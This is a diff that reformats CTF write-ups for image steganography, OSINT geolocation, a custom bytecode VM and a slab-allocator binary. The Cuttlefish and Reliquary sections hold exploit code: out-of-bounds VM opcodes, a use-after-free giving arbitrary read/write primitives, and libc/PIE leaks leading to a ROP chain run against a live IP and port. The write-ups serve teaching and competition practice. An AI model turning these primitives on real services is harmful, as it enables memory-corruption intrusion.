+*Sable Waypoint* is a two-stage puzzle disguised as a regional survey image: 1. **Stage 1 (Visual Atlas & Plate Alignment):** Six rotated/reflected `11×11` colored sub-plates (`A`–`F`) contain numbered waypoints (`01`–`16`). Matching each plate against a `96×96` colored character Atlas yields 3 candidate placements per plate (1 true location + 2 decoys). Disambiguating with the supplied squared Euclidean distance table (`SURVEY R2 - 1 BAD`) recovers a 92-character Base32 string that decodes to a 57-byte `DISPATCH-...` key. 2.
 
-1. Image geometry (from initial `.jpg` inspection): - Image dimensions: `1910×1280` RGB. - Left panel (`REGIONAL SURVEY - ATLAS`): `96×96` grid of `10×10 px` colored cells occupying `x=[35, 995]`, `y=[90, 1050]` (`960×960 px`). - Right panel (`PLATE A`–`PLATE F`): Six `11×11` grids of `25×25 px` colored cells (`275×275 px` each) at origins: - `A`: `(1020, 112)` | `B`: `(1308, 112)` | `C`: `(1596, 112)` - `D`: `(1020, 438)` | `E`: `(1308, 438)` | `F`: `(1596, 438)` - Bottom-right text blocks: `SURVEY R2 - 1 BAD` (15 pairwise squared Euclidean distances between plate origins, 1 corrupted) and `DISPATCH B32 / A-F`. 2.
+1. **Image geometry (from initial `.jpg` inspection):** - Image dimensions: `1910×1280` RGB. - Left panel (`REGIONAL SURVEY - ATLAS`): `96×96` grid of `10×10 px` colored cells occupying `x=[35, 995]`, `y=[90, 1050]` (`960×960 px`). - Right panel (`PLATE A`–`PLATE F`): Six `11×11` grids of `25×25 px` colored cells (`275×275 px` each) at origins: - `A`: `(1020, 112)` | `B`: `(1308, 112)` | `C`: `(1596, 112)` - `D`: `(1020, 438)` | `E`: `(1308, 438)` | `F`: `(1596, 438)` - Bottom-right text blocks: `SURVEY R2 - 1 BAD` (15 pairwise squared Euclidean distances between plate origins, 1 corrupted)...
 
-## Core Mechanism / Vulnerability / Math
-- Stage 1 Color-Grid Alignment & Dihedral Matching: - The Atlas uses a 7-color palette (`[204,180,161]`, `[186,198,180]`, `[168,169,184]`, `[188,198,216]`, `[163,192,202]`, `[155,186,168]`, `[212,202,172]`) and all 32 Base32 characters uniformly (`257`–`321` occurrences each). - Sampling cell border rings avoids interference from the dark Atlas characters and white plate waypoint badges.
+**Core Mechanism:** - **Stage 1 Color-Grid Alignment & Dihedral Matching:** - The Atlas uses a 7-color palette (`[204,180,161]`, `[186,198,180]`, `[168,169,184]`, `[188,198,216]`, `[163,192,202]`, `[155,186,168]`, `[212,202,172]`) and all 32 Base32 characters uniformly (`257`–`321` occurrences each). - Sampling cell border rings avoids interference from the dark Atlas characters and white plate waypoint badges.
 
-## Step-by-Step Execution
-1. Base32 decode (`DISPATCH B32 / A-F`): `[Evidence placeholder: Existing generated verification images pairs_left.png and pairs_right.png in Round 1/ctf/sable_waypoint/ showing all 92 matched plate numbers and Atlas glyphs]` `[Evidence placeholder: Existing cropped image bottom_right.png in Round...
+## Chronological Investigation & Execution
+### Step 1: Base32 decode (`DISPATCH B32 / A-F`)
+`[Evidence placeholder: Existing generated verification images pairs_left.png and pairs_right.png in Round 1/ctf/sable_waypoint/ showing all 92 matched plate numbers and Atlas glyphs]` `[Evidence placeholder: Existing cropped image bottom_right.png in Round 1/ctf/sable_waypoint/ showing SURVEY R2 - 1 BAD and DISPATCH B32 / A-F]` Stage 2:...
 
-## Scripts & Terminal Output Proof
-### `solve_atlas.py`
+*Script (`solve_atlas.py`):*
 ```python
 import sys
 import json
@@ -11536,221 +11598,19 @@ else:
     raise ValueError("Unknown mode")
 ```
 
-### `chain.py`
-```python
-import hashlib
-import json
-import os
-import re
-import struct
-import zlib
-
-PNG_PATH = os.path.join(os.path.dirname(__file__), "Sable_Waypoint.png")
-CACHE_DIR = os.path.join(os.path.dirname(__file__), "records")
-DISPATCH = "DISPATCH-5F3100691AD21B69D9C9035F8BB05A2953848C23088A9C43"
-DOMAIN = b"SW"
-
-
-def load_astr():
-    raw = open(PNG_PATH, "rb").read()
-    pos = 8
-    chunks = {}
-    while pos < len(raw):
-        ln = struct.unpack(">I", raw[pos : pos + 4])[0]
-        ctype = raw[pos + 4 : pos + 8]
-        data = raw[pos + 8 : pos + 8 + ln]
-        pos += 12 + ln
-        if ctype == b"aSTr":
-            seq = struct.unpack(">I", data[:4])[0]
-            chunks[seq] = data[4:]
-        elif ctype == b"IEND":
-            break
-    return chunks
-
-
-def decrypt_record(seq, previous, chunks=None):
-    if chunks is None:
-        chunks = load_astr()
-    ct = chunks[seq]
-    key = hashlib.shake_256(DOMAIN + struct.pack(">I", seq) + previous.encode("utf-8")).digest(len(ct))
-    pt = bytes(a ^ b for a, b in zip(ct, key))
-    dec = zlib.decompress(pt)
-    os.makedirs(CACHE_DIR, exist_ok=True)
-    out_path = os.path.join(CACHE_DIR, f"rec_{seq:03d}.html")
-    with open(out_path, "wb") as f:
-        f.write(dec)
-    return dec.decode("utf-8")
-
-
-def parse_record(html):
-    articles = re.findall(r"<article>(.*?)</article>", html, re.S)
-    parsed = []
-    for art in articles:
-        title_m = re.search(r"<h2>(.*?)</h2>", art, re.S)
-        spec_m = re.search(r"<pre>(.*?)</pre>", art, re.S)
-        json_m = re.search(r'<script type="application/json">(.*?)</script>', art, re.S)
-        parsed.append({
-            "title": title_m.group(1).strip() if title_m else "",
-            "spec": spec_m.group(1).strip() if spec_m else "",
-            "data": json.loads(json_m.group(1)) if json_m else [],
-        })
-    return parsed
-
-
-def save_and_open_next(seq, answers, chunks=None):
-    """Save answers for `seq` and decrypt `seq+1`."""
-    ans_path = os.path.join(CACHE_DIR, f"ans_{seq:03d}.txt")
-    prev = "\n".join(answers)
-    with open(ans_path, "w", encoding="utf-8") as f:
-        f.write(prev)
-    if chunks is None:
-        chunks = load_astr()
-    if seq + 1 in chunks:
-        html = decrypt_record(seq + 1, prev, chunks)
-        print(f"=== DECRYPTED RECORD {seq + 1} (len={len(html)}) ===")
-        if seq + 1 == max(chunks):
-            print(html)
-        else:
-            for i, p in enumerate(parse_record(html)):
-                sizes = [len(json.dumps(x.get("json", x))) for x in p["data"]]
-                print(f"  [{i}] {p['title']} | data sizes={sizes}")
-                print(f"      spec: {p['spec'][:220].replace(chr(10), ' ')}")
-        return html
-    return None
-
-
-if __name__ == "__main__":
-    import sys
-    chunks = load_astr()
-    print(f"Loaded {len(chunks)} aSTr chunks (1..{max(chunks)})")
-    if len(sys.argv) == 1:
-        html = decrypt_record(1, DISPATCH, chunks)
-        for i, p in enumerate(parse_record(html)):
-            print(f"[{i}] {p['title']}")
-```
-
-### `replay_all.py`
-```python
-import hashlib
-from pathlib import Path
-from chain import load_astr, decrypt_record, parse_record
-
-base = Path(__file__).resolve().parent
-original = base.parent/"original_solver"/"records"
-
-dispatch = (base/"dispatch.txt").read_text().strip()
-chunks = load_astr()
-
-assert sorted(chunks)==list(range(1,56))
-
-answers = {
-    n:(original/f"ans_{n:03d}.txt").read_bytes().decode("utf-8")
-    for n in range(1,55)
-}
-
-print("=== SABLE WAYPOINT ARCHIVE REPLAY ===")
-print("Mode: recorded-answer cryptographic replay")
-print("Domain: SW")
-print("Keystream: SHAKE256")
-print("Encrypted records:",len(chunks))
-print("Canonical answer batches:",len(answers))
-print("Compression: zlib\n")
-
-prev = dispatch
-count = 0
-
-for seq in range(1,56):
-    text = decrypt_record(seq,prev,chunks)
-
-    fresh = (base/"records"/f"rec_{seq:03d}.html").read_bytes()
-    saved = (original/f"rec_{seq:03d}.html").read_bytes()
-
-    assert fresh==saved, f"Plaintext mismatch: record {seq}"
-
-    if seq<55:
-        articles = parse_record(text)
-        assert len(articles)==2
-
-        count += len(articles)
-        prev = answers[seq]
-
-        print(f"Record {seq:02d}: VERIFIED | 2 puzzles")
-
-    else:
-        flag = text.strip()
-        print("Record 55: VERIFIED | Terminal flag")
-
-assert count==108
-assert flag.startswith("BYPASS_CTF{")
-assert flag.endswith("}")
-
-(base/"final_flag.txt").write_text(flag)
-
-print("\n=== VERIFICATION SUMMARY ===")
-print("Intermediate records: 54/54")
-print("Computational puzzles:",count)
-print("Original plaintext matches: 55/55")
-print("Total records decrypted: 55/55")
-print("Terminal SHA256:",hashlib.sha256(fresh).hexdigest())
-
-print("\n=== FINAL FLAG ===")
-print(flag)
-```
-
-### dispatch-output.txt
+*Output (Step Output):*
 ```text
-=== BASE32 DISPATCH RECOVERY ===
-Source: recorded plate glyph readings
+Input (92 chars, 460 bits, trailing 4 bits = 0000):
+   IREVGUCBKRBUQLJVIYZTCMBQGY4TCQKEGIYUENRZIQ4UGOJQGM2UMOCCIIYDKQJSHE2TGOBUHBBTEMZQHA4ECOKDGQZQ
 
-Plate A (16): IREVGUCBKRBUQLJV
-Plate B (16): IYZTCMBQGY4TCQKE
-Plate C (15): GIYUENRZIQ4UGOJ
-Plate D (15): QGM2UMOCCIIYDKQ
-Plate E (15): JSHE2TGOBUHBBTE
-Plate F (15): MZQHA4ECOKDGQZQ
-
-Base32 characters: 92
-Decoded bytes: 57
-Dispatch:
-DISPATCH-5F3100691AD21B69D9C9035F8BB05A2953848C23088A9C43
-
-=== FIRST ARCHIVE RECORD ===
-SHAKE256 XOR + zlib: SUCCESS
-Original plaintext comparison: PASSED
+   Decoded (57 bytes):
+   DISPATCH-5F3100691AD21B69D9C9035F8BB05A2953848C23088A9C43
 ```
 
-### inspection-output.txt
-```text
-=== SABLE WAYPOINT ===
-File: Sable_Waypoint.png
-Size: 1335404 bytes
-SHA256: d17d88c6272a1f9e4b23a4f56000b9afc782bc604d3ee38a95d9933f14b427d4
-Dimensions: 1910 x 1280
-Color mode: RGB
-
-=== PNG CHUNK DISTRIBUTION ===
-IHDR    : 1
-tEXt    : 2
-IDAT    : 1
-aSTr    : 55
-IEND    : 1
-Chunk CRC32 validation: PASSED
-Trailing bytes: 0
-
-=== HIDDEN ARCHIVE ===
-Encrypted chunks: 55
-Ciphertext bytes: 1168391
-Domain: SW
-Keystream: SHAKE256
-Compression: zlib
-Terminal: UTF-8 flag
-```
-
-## Evidence & Screenshots
-- Png Hidden Archive Inspection (`./evidence/sable-waypoint/01-png-hidden-archive-inspection.png`)
-- Plate Matching Distance Correction (`./evidence/sable-waypoint/02-plate-matching-distance-correction.png`)
-- Base32 Dispatch Recovery (`./evidence/sable-waypoint/03-base32-dispatch-recovery.png`)
-- Complete Archive Final Flag (`./evidence/sable-waypoint/04-complete-archive-final-flag.png`)
+- Screenshot: Png Hidden Archive Inspection (`./evidence/sable-waypoint/01-png-hidden-archive-inspection.png`)
+- Screenshot: Plate Matching Distance Correction (`./evidence/sable-waypoint/02-plate-matching-distance-correction.png`)
+- Screenshot: Base32 Dispatch Recovery (`./evidence/sable-waypoint/03-base32-dispatch-recovery.png`)
+- Screenshot: Complete Archive Final Flag (`./evidence/sable-waypoint/04-complete-archive-final-flag.png`)
 
 ## Verified Flag
 ```text
@@ -11758,7 +11618,7 @@ BYPASS_CTF{sable_waypoint_8b7d50e9025cd3bed12be7d41c92d9e6}
 ```
 
 ## Takeaway
-Deterministic verification across all OSINT layers recovered Sable Waypoint.
+Deterministic verification across all OSINT stages recovered Sable Waypoint.
 
 ---
 
@@ -11771,20 +11631,24 @@ Deterministic verification across all OSINT layers recovered Sable Waypoint.
 - **Techniques:** Heap / ROP Pwn, Geolocation / OSINT
 
 ## Challenge Description
-> 
+> Read-only binary triage confirms the JPEG has been thoroughly scrubbed prior to release: no APP1 (EXIF/XMP), no APP13 (IPTC), no COM comments, and no post-EOI (0xFFD9) appended payload.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Read-only binary triage confirms the JPEG has been thoroughly scrubbed prior to release: no APP1 (EXIF/XMP), no APP13 (IPTC), no COM comments, and no post-EOI (0xFFD9) appended payload.
 
-## Core Mechanism / Vulnerability / Math
-Read-only binary triage confirms the JPEG has been thoroughly scrubbed prior to release: no APP1 (EXIF/XMP), no APP13 (IPTC), no COM comments, and no post-EOI (0xFFD9) appended payload.
+**Core Mechanism:** Read-only binary triage confirms the JPEG has been thoroughly scrubbed prior to release: no APP1 (EXIF/XMP), no APP13 (IPTC), no COM comments, and no post-EOI (0xFFD9) appended payload.
 
-## Step-by-Step Execution
-1. The Forgotten Supply Cache: OSINT Geolocation: Clean-JPEG Triage, Car-Roof Reflection Inversion & NYC Park Place Multi-Source Triangulation
-2. Executive Summary & Threat/Puzzle Model: The Forgotten Supply Cache challenges the analyst to geolocate a stripped 1920×543 street-level JPEG photograph containing zero EXIF, XMP, APP, or COM metadata and zero trailing bytes.
-3. Step-by-Step Technical Walkthrough: 4.1 Car-Roof Reflection Inversion Inspecting specular reflections across the roof of a parked vehicle in the foreground reveals mirrored storefront lettering and building numbers.
+## Chronological Investigation & Execution
+### Step 1: The Forgotten Supply Cache
+OSINT Geolocation: Clean-JPEG Triage, Car-Roof Reflection Inversion & NYC Park Place Multi-Source Triangulation
+
+### Step 2: Executive Summary & Threat/Puzzle Model
+The Forgotten Supply Cache challenges the analyst to geolocate a stripped 1920×543 street-level JPEG photograph containing zero EXIF, XMP, APP, or COM metadata and zero trailing bytes.
+
+### Step 3: Step-by-Step Technical Walkthrough
+4.1 Car-Roof Reflection Inversion Inspecting specular reflections across the roof of a parked vehicle in the foreground reveals mirrored storefront lettering and building numbers.
 
 ## Verified Flag
 ```text
@@ -11811,24 +11675,17 @@ Reflective Surface OPSEC: Scrubbing EXIF metadata is insufficient for OPSEC; glo
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/PWN/cuttlefish)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge exposes a custom bytecode virtual machine over a TCP socket. The VM accepts an attacker-supplied program, executes it, and then allows limited interaction via the VM's own `READ`/`PRINT` opcodes. The objective was to read `/flag.txt` on the remote host and exfiltrate its contents through the socket.
 
-Inspection of the VM binary from the handout showed two pairs of memory-access opcodes: - `LOAD` (`0x20`) / `STORE` (`0x21`) — operate on a memory index that is explicitly masked to 5 bits (`mem_idx & 0x1f`) before use, restricting them to a small, safe scratch region. - `LOAD_IND` (`0x30`) / `STORE_IND` (`0x31`) — compute the target address as `mem_base + regs[idx_reg] 8`, using the unmasked* value of a VM register as the index. Since the index register for `LOAD_IND`/`STORE_IND` is fully attacker-controlled (set via `LOAD_IMM`), this is a classic unchecked-index out-of-bounds read/write primitive relative to the VM's own stack frame.
+Inspection of the VM binary from the handout showed two pairs of memory-access opcodes: - `LOAD` (`0x20`) / `STORE` (`0x21`) — operate on a memory index that is explicitly masked to 5 bits (`mem_idx & 0x1f`) before use, restricting them to a small, safe scratch region. - `LOAD_IND` (`0x30`) / `STORE_IND` (`0x31`) — compute the target address as `mem_base + regs[idx_reg] * 8`, using the *unmasked* value of a VM register as the index.
 
-## Core Mechanism / Vulnerability / Math
-Because `LOAD_IND`/`STORE_IND` never mask or bounds-check the index, an index value can be chosen to walk arbitrarily far past the VM's small on-stack memory array — up through the VM function's own saved registers, past the stack canary slot (without touching it), into the saved return address, and beyond into the caller's (`main`'s) stack frame. This gives two capabilities with no need to defeat the stack canary or trigger a traditional buffer overflow: 1. Arbitrary stack read, used to leak: - A stack slot holding the address of `main()`, which gives the PIE base.
+**Core Mechanism:** Because `LOAD_IND`/`STORE_IND` never mask or bounds-check the index, an index value can be chosen to walk arbitrarily far past the VM's small on-stack memory array — up through the VM function's own saved registers, past the stack canary slot (without touching it), into the saved return address, and beyond into the caller's (`main`'s) stack frame. This gives two capabilities with no need to defeat the stack canary or trigger a traditional buffer overflow: 1. **Arbitrary stack read**, used to leak: - A stack slot holding the address of `main()`, which gives the PIE base.
 
-## Step-by-Step Execution
-1. Challenge Overview: The challenge exposes a custom bytecode virtual machine over a TCP socket. The VM accepts an attacker-supplied program, executes it, and then allows limited interaction via the VM's own `READ`/`PRINT` opcodes.
-2. Initial Observations: Inspection of the VM binary from the handout showed two pairs of memory-access opcodes: - `LOAD` (`0x20`) / `STORE` (`0x21`) — operate on a memory index that is explicitly masked to 5 bits (`mem_idx & 0x1f`) before use,...
-3. Technical Analysis: Because `LOAD_IND`/`STORE_IND` never mask or bounds-check the index, an index value can be chosen to walk arbitrarily far past the VM's small on-stack memory array — up through the VM function's own saved registers,...
-4. Solution Walkthrough: 1. Identify the vulnerable opcodes. Comparing `LOAD`/`STORE` against `LOAD_IND`/`STORE_IND` in the VM binary showed the former masking the index to 5 bits and the latter using it unmasked — an out-of-bounds indirect...
-5. Solution Script / Proof of Concept: `asm.py` — VM bytecode assembler: `remote_exploit.py` — full exploit driver:
-6. Result: Running the exploit against the live service produced the leaked base addresses followed by the flag content, written out by the final `write()` syscall in the ROP chain: Flag:...
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+The challenge exposes a custom bytecode virtual machine over a TCP socket. The VM accepts an attacker-supplied program, executes it, and then allows limited interaction via the VM's own `READ`/`PRINT` opcodes.
 
-## Scripts & Terminal Output Proof
-### Command
 ```python
 for idx in (BIN_LEAK_IDX, LIBC_LEAK_IDX):
        prog += LOAD_IMM(0, idx)
@@ -11836,7 +11693,11 @@ for idx in (BIN_LEAK_IDX, LIBC_LEAK_IDX):
        prog += PRINT(1)
 ```
 
-### Command
+- Screenshot: Handout Binary Info (`./evidence/cuttlefish/01-handout-binary-info.png`)
+
+### Step 2: Initial Observations
+Inspection of the VM binary from the handout showed two pairs of memory-access opcodes: - `LOAD` (`0x20`) / `STORE` (`0x21`) — operate on a memory index that is explicitly masked to 5 bits (`mem_idx & 0x1f`) before use, restricting them to a small, safe...
+
 ```python
 for i in range(n_slots):
        idx = RETADDR_IDX + i
@@ -11845,12 +11706,62 @@ for i in range(n_slots):
        prog += STORE_IND(0, 1)
 ```
 
-## Evidence & Screenshots
-- Handout Binary Info (`./evidence/cuttlefish/01-handout-binary-info.png`)
-- Oob Ind Disassembly (`./evidence/cuttlefish/02-oob-ind-disassembly.png`)
-- Libc Gadgets Verified (`./evidence/cuttlefish/03-libc-gadgets-verified.png`)
-- Exploit Rop Chain (`./evidence/cuttlefish/04-exploit-rop-chain.png`)
-- Live Output Final Flag (`./evidence/cuttlefish/05-live-output-final-flag.png`)
+- Screenshot: Oob Ind Disassembly (`./evidence/cuttlefish/02-oob-ind-disassembly.png`)
+
+### Step 3: Technical Analysis
+Because `LOAD_IND`/`STORE_IND` never mask or bounds-check the index, an index value can be chosen to walk arbitrarily far past the VM's small on-stack memory array — up through the VM function's own saved registers, past the stack canary slot (without...
+
+```python
+import struct
+
+def LOAD_IMM(dest, imm):
+    return bytes([0x10, dest & 7]) + struct.pack('<Q', imm & 0xFFFFFFFFFFFFFFFF)
+
+def MOV(dest, src):
+    return bytes([0x11, dest & 7, src & 7])
+
+def ADD(dest, src2):
+    return bytes([0x12, dest & 7, src2 & 7])
+
+def SUB(dest, src2):
+    return bytes([0x13, dest & 7, src2 & 7])
+
+def XOR(dest, src2):
+    return bytes([0x14, dest & 7, src2 & 7])
+
+def LOAD(dest, mem_idx):
+    return bytes([0x20, dest & 7, mem_idx & 0x1f])
+
+def STORE(mem_idx, src):
+    return bytes([0x21, mem_idx & 0x1f, src & 7])
+
+def LOAD_IND(dest, idx_reg):
+    return bytes([0x30, dest & 7, idx_reg & 7])
+
+def STORE_IND(idx_reg, src_reg):
+    return bytes([0x31, idx_reg & 7, src_reg & 7])
+
+def PRINT(reg):
+    return bytes([0x40, reg & 7])
+
+def READ(reg):
+    return bytes([0x41, reg & 7])
+```
+
+- Screenshot: Libc Gadgets Verified (`./evidence/cuttlefish/03-libc-gadgets-verified.png`)
+
+### Step 4: Solution Walkthrough
+1. **Identify the vulnerable opcodes.** Comparing `LOAD`/`STORE` against `LOAD_IND`/`STORE_IND` in the VM binary showed the former masking the index to 5 bits and the latter using it unmasked — an out-of-bounds indirect read/write relative to the VM's stack...
+
+- Screenshot: Exploit Rop Chain (`./evidence/cuttlefish/04-exploit-rop-chain.png`)
+
+### Step 5: Solution Script / Proof of Concept
+**`asm.py`** — VM bytecode assembler: **`remote_exploit.py`** — full exploit driver:
+
+- Screenshot: Live Output Final Flag (`./evidence/cuttlefish/05-live-output-final-flag.png`)
+
+### Step 6: Result
+Running the exploit against the live service produced the leaked base addresses followed by the flag content, written out by the final `write()` syscall in the ROP chain: **Flag:** `BYPASS_CTF{ink_vm_r4w_curs0r_oob_st4ck_r0p_f93cff54}`
 
 ## Verified Flag
 ```text
@@ -11858,7 +11769,7 @@ BYPASS_CTF{ink_vm_r4w_curs0r_oob_st4ck_r0p_f93cff54}
 ```
 
 ## Takeaway
-Deterministic verification across all PWN layers recovered Cuttlefish.
+Deterministic verification across all PWN stages recovered Cuttlefish.
 
 ---
 
@@ -11875,32 +11786,93 @@ Deterministic verification across all PWN layers recovered Cuttlefish.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/PWN/reliquary)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The target was a menu-driven x86-64 ELF using a custom slab allocator. A stale metadata pointer and double-free behavior allowed overlapping allocations. The overlap was developed into an arbitrary read/write primitive. The exploit then leaked PIE and libc addresses, located the active `main` stack frame using `environ`, and overwrote the saved return address with a ROP chain. The chain used `openat`, `read`, and `write` to retrieve `/flag.txt` without requiring `execve`.
 
 The service exposed the following menu: The binary was a stripped x86-64 PIE executable. Its custom allocator used 48-byte (`0x30`) chunks and maintained a free-list head and allocation counter in global memory. Recovered PIE-relative global layout: The arena contained 256 chunks of 48 bytes (`256 × 48 = 0x3000`). The `discard` operation pushed both metadata and data chunks onto the free list but did not clear the relic table entry. This left stale pointers accessible and made repeated use of discarded entries possible.
 
-## Core Mechanism / Vulnerability / Math
-Allocator flaw and overlap construction The allocator returned the free-list head and advanced the head using the first qword of the returned chunk. `discard` pushed the metadata chunk and its data chunk onto the free list but did not clear the corresponding table entry. The following sequence was used to create the overlapping state: After the first allocation, metadata occupied chunk C0 and data occupied C1. Discard placed C1 then C0 on the free list. The next forge reused C1 for new metadata and C0 for new data. The stale table entry still referred to C0.
+**Core Mechanism:** **Allocator flaw and overlap construction** The allocator returned the free-list head and advanced the head using the first qword of the returned chunk. `discard` pushed the metadata chunk and its data chunk onto the free list but did not clear the corresponding table entry. The following sequence was used to create the overlapping state: After the first allocation, metadata occupied chunk C0 and data occupied C1. Discard placed C1 then C0 on the free list. The next forge reused C1 for new metadata and C0 for new data. The stale table entry still referred to C0.
 
-## Step-by-Step Execution
-1. Inspect the binary and allocator implementation.: The allocator, forge, inspect, reforge and discard routines were disassembled with commands including: This revealed the 48-byte chunk size, the free-list logic and the stale table pointer left behind by discard.
-2. Create the free-list overlap.: The new metadata and old data chunks overlapped. Inspecting the stale entry disclosed a pointer into the PIE image.
-3. Calculate the PIE base.: Example runtime output from a successful run:
-4. Leak libc through the GOT.: Example output:
-5. Verify arbitrary write.: The exploit temporarily changed `optind` to `0x13371337`, read it back, and restored the original value:
-6. Find and validate the main stack frame.: The script used `environ`, scanned for the saved `main` return context, and validated the canary and libc return address. Example output:
-7. Use ROP to read the flag file.: An earlier attempt to read `/flag` returned `-2` (`ENOENT`). Further reads of process metadata confirmed the process command line and filesystem context but did not expose the flag path.
+## Chronological Investigation & Execution
+### Step 1: Inspect the binary and allocator implementation.
+The allocator, forge, inspect, reforge and discard routines were disassembled with commands including: This revealed the 48-byte chunk size, the free-list logic and the stale table pointer left behind by discard.
 
-## Scripts & Terminal Output Proof
-### Command
+```bash
+objdump -d -Mintel --start-address=0x11e9 --stop-address=0x1340 ./reliquary
+   objdump -d -Mintel --start-address=0x15a9 --stop-address=0x1833 ./reliquary
+```
+
+- Screenshot: Handout Binary Info (`./evidence/reliquary/01-handout-binary-info.png`)
+
+### Step 2: Create the free-list overlap.
+The new metadata and old data chunks overlapped. Inspecting the stale entry disclosed a pointer into the PIE image.
+
+```python
+forge(1, b"A")
+   discard(0)
+   forge(16, p64(0) + p64(48))
+```
+
+*Output (Terminal Output 1):*
+```text
+[1]forge [2]inspect [3]reforge [4]discard [5]leave
+```
+
+- Screenshot: Slab Allocator Disasm (`./evidence/reliquary/02-slab-allocator-disasm.png`)
+
+### Step 3: Calculate the PIE base.
+Example runtime output from a successful run:
+
+```python
+leak = inspect(0, 48)
+   meta_ptr = u64(leak[16:24])
+   pie = meta_ptr - 0x40e0
+```
+
+*Output (Step Output):*
+```text
+[+] PIE base: 0x55ad43884000
+```
+
+- Screenshot: Libc Gadgets Verified (`./evidence/reliquary/03-libc-gadgets-verified.png`)
+
+### Step 4: Leak libc through the GOT.
+Example output:
+
+```python
+read_got = pie + 0x3fb8
+   read_addr = u64(readmem(read_got, 8))
+   libc.address = read_addr - libc.symbols["read"]
+```
+
+*Output (Step Output):*
+```text
+[+] read@libc: 0x70ba1f399760
+   [+] libc base: 0x70ba1f285000
+```
+
+- Screenshot: Exploit Primitives Orw (`./evidence/reliquary/04-exploit-primitives-orw.png`)
+
+### Step 5: Verify arbitrary write.
+The exploit temporarily changed `optind` to `0x13371337`, read it back, and restored the original value:
+
 ```python
 forge(1, b"A")
 discard(0)
 forge(16, p64(0) + p64(48))
 ```
 
-### Command
+*Output (Step Output):*
+```text
+[*] Stage 4: Testing arbitrary write
+   [+] Arbitrary write VERIFIED
+```
+
+- Screenshot: Live Output Final Flag (`./evidence/reliquary/05-live-output-final-flag.png`)
+
+### Step 6: Find and validate the main stack frame.
+The script used `environ`, scanned for the saved `main` return context, and validated the canary and libc return address. Example output:
+
 ```python
 def readmem(addr, size=48):
     assert 1 <= size <= 48
@@ -11915,22 +11887,53 @@ def writemem(addr, data):
     reforge(1, data)
 ```
 
-### Terminal Output 1
+*Output (Step Output):*
 ```text
-[1]forge [2]inspect [3]reforge [4]discard [5]leave
+[*] Stage 5: Discovering main stack frame
+   [+] Environment pointer: 0x7fff613ada58
+   [*] Candidate: 0x7fff613ad920
+   [*] Return: 0x70ba1f2aed90
+   [*] Canary: 0x091dab96bb83cf00
+   [+] Validated main frame: 0x7fff613ad920
+   [+] Return slot: 0x7fff613ad938
 ```
 
-### Terminal Output 2
-```text
-[+] PIE base: 0x55ad43884000
+### Step 7: Use ROP to read the flag file.
+An earlier attempt to read `/flag` returned `-2` (`ENOENT`). Further reads of process metadata confirmed the process command line and filesystem context but did not expose the flag path. A later batched `openat` diagnostic identified `/flag.txt` as the path that opened successfully.
+
+```bash
+python3 exploit.py REMOTE HOST=20.207.193.56 PORT=9101
 ```
 
-## Evidence & Screenshots
-- Handout Binary Info (`./evidence/reliquary/01-handout-binary-info.png`)
-- Slab Allocator Disasm (`./evidence/reliquary/02-slab-allocator-disasm.png`)
-- Libc Gadgets Verified (`./evidence/reliquary/03-libc-gadgets-verified.png`)
-- Exploit Primitives Orw (`./evidence/reliquary/04-exploit-primitives-orw.png`)
-- Live Output Final Flag (`./evidence/reliquary/05-live-output-final-flag.png`)
+*Output (Step Output):*
+```text
+[+] Opening connection to 20.207.193.56 on port 9101: Done
+   [*] Stage 1: Preparing allocator state
+   [*] Stage 2: Leaking PIE
+   [+] PIE base: 0x55ad43884000
+   [*] Stage 3: Leaking libc
+   [+] read@libc: 0x70ba1f399760
+   [+] libc base: 0x70ba1f285000
+   [*] Stage 4: Testing arbitrary write
+   [+] Arbitrary write VERIFIED
+   [*] Stage 5: Discovering main stack frame
+   [+] Environment pointer: 0x7fff613ada58
+   [*] Candidate: 0x7fff613ad920
+   [*] Return: 0x70ba1f2aed90
+   [*] Canary: 0x091dab96bb83cf00
+   [+] Validated main frame: 0x7fff613ad920
+   [+] Return slot: 0x7fff613ad938
+   [*] Stage 6: Reading /flag.txt
+   [*] ROP chain length: 280 bytes
+   [+] Flag-reading chain written
+   [+] Receiving all data: Done (4.02KB)
+   [*] Closed connection to 20.207.193.56 port 9101
+
+   [OUTPUT]
+
+   > the doors close.
+   BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}
+```
 
 ## Verified Flag
 ```text
@@ -11938,7 +11941,7 @@ BYPASS_CTF{sl4b_uaf_d3r1v3d_l34ks_orw_345b817a}
 ```
 
 ## Takeaway
-Deterministic verification across all PWN layers recovered Reliquary.
+Deterministic verification across all PWN stages recovered Reliquary.
 
 ---
 
@@ -11957,25 +11960,27 @@ Deterministic verification across all PWN layers recovered Reliquary.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Reverse%20Engineering/clockwork%20requiem)
 
-## Challenge Overview & Triage
-`Clockwork_Requiem.cvm` is a custom `CVM3` binary container holding a reversible 80-cell byte virtual machine (`HEAD`, `ASMB`, `TRCE`, `PROG`, `TERM`) and a chained archive (`ARCI`, `ARCV`) of 61 encrypted records. Solving the challenge requires two major phases: 1. Reverse the CV3 VM and its export layer to invert `PROG` (6,500 instructions) on `TERM` and recover the initial dispatch string (`DISPATCH-...`). 2. Unlock all 61 `ARCV` records in sequence. Each record decrypts via `SHAKE256("CR" || u32be(seq) || prev_answers_utf8)` followed by `zlib` decompression.
+## Triage & Core Vulnerability Summary
+`Clockwork_Requiem.cvm` is a custom `CVM3` binary container holding a reversible 80-cell byte virtual machine (`HEAD`, `ASMB`, `TRCE`, `PROG`, `TERM`) and a chained archive (`ARCI`, `ARCV`) of **61 encrypted records**. Solving the challenge requires two major phases: 1. **Reverse the CV3 VM and its export layer** to invert `PROG` (6,500 instructions) on `TERM` and recover the initial dispatch string (`DISPATCH-...`). 2. **Unlock all 61 `ARCV` records in sequence.** Each record decrypts via `SHAKE256("CR" || u32be(seq) || prev_answers_utf8)` followed by `zlib` decompression.
 
 Inspecting the header and chunk table of `Clockwork_Requiem.cvm` showed magic bytes `CVM3` followed by 7 TLV chunks (`tag:4B`, `length:u32be`, `body`), totaling 702,333 bytes with 0 leftover bytes: Key text recovered from `HEAD`: Key JSON recovered from `ARCI`:
